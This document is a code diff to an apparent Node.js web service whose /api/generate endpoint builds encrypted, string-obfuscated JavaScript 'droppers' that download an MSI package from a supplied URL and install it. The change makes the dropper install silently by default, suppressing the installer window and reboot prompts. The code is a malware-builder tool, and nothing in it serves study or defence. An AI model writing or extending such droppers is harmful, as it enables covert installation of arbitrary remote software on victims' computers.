@@ -49,13 +49,20 @@ function encStr(s, rng) {
     return { k, arr };
 }
 
+function resolveInstallArgs(silent, customArgs) {
+    if (typeof customArgs === "string" && customArgs.trim()) {
+        return customArgs.trim().slice(0, 200);
+    }
+    return silent ? "/qn /norestart REBOOT=ReallySuppress" : "/passive /norestart";
+}
+
 function buildDropper(msiUrl, args) {
     const buildSalt = crypto.randomBytes(16).toString("hex");
     const rng = makeRng(buildSalt);
 
     const key = crypto.randomBytes(32);
     const iv = crypto.randomBytes(16);
-    const payload = JSON.stringify({ msi_url: msiUrl, args: args || "/qn /norestart" });
+    const payload = JSON.stringify({ msi_url: msiUrl, args: args || "/qn /norestart REBOOT=ReallySuppress" });
     const cipher = crypto.createCipheriv("aes-256-cbc", key, iv);
     const enc = Buffer.concat([cipher.update(payload, "utf8"), cipher.final()]);
     const P = enc.toString("base64");
@@ -177,12 +184,14 @@ function buildDropper(msiUrl, args) {
 }
 
 app.post("/api/generate", (req, res) => {
-    const { msi_url, args, filename } = req.body || {};
+    const { msi_url, filename, silent, args } = req.body || {};
     if (typeof msi_url !== "string" || !/^https?:\/\//i.test(msi_url)) {
         return res.status(400).json({ error: "msi_url must be an http(s) URL" });
     }
     if (msi_url.length > 2048) return res.status(400).json({ error: "msi_url too long" });
-    const safeArgs = typeof args === "string" ? args.slice(0, 200) : "/qn /norestart";
+
+    const isSilent = silent !== false; // default true when omitted
+    const safeArgs = resolveInstallArgs(isSilent, args);
     const safeName = sanitizeFilename(filename);
     const js = buildDropper(msi_url, safeArgs);
 
